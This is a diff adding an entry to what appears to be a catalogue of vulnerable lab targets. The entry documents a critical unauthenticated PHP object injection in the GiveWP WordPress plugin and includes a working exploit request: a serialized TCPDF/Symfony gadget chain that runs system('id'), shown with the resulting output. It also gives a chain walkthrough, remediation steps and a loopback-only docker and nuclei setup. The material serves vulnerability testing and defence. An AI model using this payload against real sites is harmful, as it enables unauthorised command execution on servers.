@@ -1,5 +1,85 @@
 [
   {
+    "id": "vt-2026-82222",
+    "info": {
+      "name": "GiveWP - Unauthenticated PHP Object Injection to RCE",
+      "author": "omarkurt",
+      "description": "GiveWP donation plugin versions 4.16.5.1 through 4.16.7.1 contain an\nunauthenticated PHP object injection vulnerability that leads to remote code\nexecution. A GiveWP registration action creates and authenticates a\nlow-privilege donor even when WordPress registration is disabled. That user\nstores a serialized PHP object graph in their own profile name metadata,\nwhich GiveWP later persists in a donation session and revives with an\nunrestricted maybe_unserialize(). The revived TCPDF/Symfony-Session gadget\nchain reaches call_user_func_array('system', ...) and executes an\nattacker-supplied command as the web-server user.\n",
+      "type": "CVE",
+      "targets": [
+        "givewp",
+        "wordpress"
+      ],
+      "cve": "CVE-2026-82222",
+      "cwe": "CWE-502",
+      "cvss": {
+        "score": "10.0",
+        "severity": "critical",
+        "metrics": "CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:C/C:H/I:H/A:H"
+      },
+      "affected_versions": [
+        "GiveWP <= 4.16.7.1"
+      ],
+      "fixed_version": "4.16.7.2",
+      "tags": [
+        "givewp",
+        "wordpress",
+        "wp-plugin",
+        "deserialization",
+        "object-injection",
+        "rce",
+        "unauthenticated",
+        "cve-2026"
+      ],
+      "references": [
+        "https://vulnerabletarget.com/VT-2026-82222",
+        "https://patchstack.com/articles/unauthenticated-php-object-injection-to-remote-code-execution-on-givewp/",
+        "https://www.cve.org/CVERecord?id=CVE-2026-82222",
+        "https://github.com/impress-org/givewp/commit/845acaa76feca99cc4c0eddfe2af908f8b69d1ac",
+        "https://wordpress.org/plugins/give/"
+      ]
+    },
+    "vulnerabilities": [
+      {
+        "id": "object_injection_rce",
+        "name": "Object injection via donor profile name metadata reaching system()",
+        "cwe": "CWE-502",
+        "endpoint": "/wp-admin/profile.php",
+        "method": "POST",
+        "param": "last_name",
+        "location": "body",
+        "auth_required": false,
+        "description": "After unauthenticated registration through give_action=user_register, the\ndonor stores a serialized TCPDF object graph in last_name. GiveWP saves it\nin a donation purchase session and later calls maybe_unserialize() without\nallowed_classes restriction. Automatic destruction of the TCPDF object\niterates a Symfony Session whose storage is a GiveWP DonorFactory, routing\ngetBag($attributeName) through ProviderForwarder::__call to system(),\nexecuting attributeName as a shell command.\n",
+        "request": "POST /wp-admin/profile.php HTTP/1.1\nHost: {{Hostname}}\nContent-Type: application/x-www-form-urlencoded\nCookie: <donor auth cookie from give_action=user_register>\n\n_wpnonce={{profile_nonce}}&from=profile&action=update&user_id={{user_id}}&first_name=Test&last_name=O%3A5%3A%22TCPDF%22%3A2%3A%7Bs%3A7%3A%22file_id%22%3Bs%3A1%3A%22x%22%3Bs%3A9%3A%22imagekeys%22%3BO%3A61%3A%22Give%5C%5C%5C%5CVendors%5C%5C%5C%5CSymfony%5C%5C%5C%5CComponent%5C%5C%5C%5CHttpFoundation%5C%5C%5C%5CSession%5C%5C%5C%5CSession%22%3A2%3A%7Bs%3A7%3A%22storage%22%3BO%3A36%3A%22Give%5C%5C%5C%5CTestData%5C%5C%5C%5CFactories%5C%5C%5C%5CDonorFactory%22%3A1%3A%7Bs%3A15%3A%22loadedProviders%22%3Ba%3A1%3A%7Bs%3A6%3A%22getBag%22%3Bs%3A6%3A%22system%22%3B%7D%7Ds%3A13%3A%22attributeName%22%3Bs%3A2%3A%22id%22%3B%7D%7D\n",
+        "response": "HTTP/1.1 500 Internal Server Error\nContent-Type: text/html\n\nuid=33(www-data) gid=33(www-data) groups=33(www-data)\n"
+      }
+    ],
+    "technical": "GiveWP 4.16.5.1 exposes a user_register action that authenticates a new donor\neven when users_can_register is 0. The donor writes a serialized graph to its\nown last_name. Give\\Helpers\\Utils::maybeSafeUnserialize() first decodes it\nwith allowed_classes => false, but a later serialization preserves the class\nnames, and includes/class-give-session.php revives the graph with an\nunrestricted maybe_unserialize(). TCPDF::__destruct() iterates the untyped\n$imagekeys, which is a Symfony Session; foreach triggers getIterator() ->\ngetBag($attributeName) -> DonorFactory::__call('getBag') ->\ncall_user_func_array('system', [$attributeName]). Four literal backslashes in\nthe HTTP carrier survive two stripping passes (4 -> 2 -> 1).\n",
+    "impact": "An unauthenticated attacker runs arbitrary operating-system commands as the\nWordPress web-server user, leading to full application and data compromise.\n",
+    "remediation": [
+      "Update GiveWP to 4.16.7.2 or later.",
+      "Audit user metadata and GiveWP sessions for serialized TCPDF, Symfony Session, or loadedProviders graphs.",
+      "Disable PHP command-execution functions (system, exec, passthru) where not required."
+    ],
+    "poc": {
+      "nuclei": [
+        "vt-2026-82222.nuclei.yaml"
+      ]
+    },
+    "providers": {
+      "docker-compose": {
+        "path": "docker-compose.yaml"
+      }
+    },
+    "post-install": [
+      "First start downloads GiveWP 4.16.5.1 from wordpress.org and provisions WordPress; allow ~1-2 minutes.",
+      "Target (loopback only): http://127.0.0.1:8089",
+      "Run: nuclei -t vt-2026-82222.nuclei.yaml -u http://127.0.0.1:8089"
+    ],
+    "category": "cves",
+    "added_date": "2026-12-18T11:19:50+03:00"
+  },
+  {
     "id": "vt-2026-126187",
     "info": {
       "name": "React Server Components / Next.js - Flight Typed-Array Deserialization RCE",
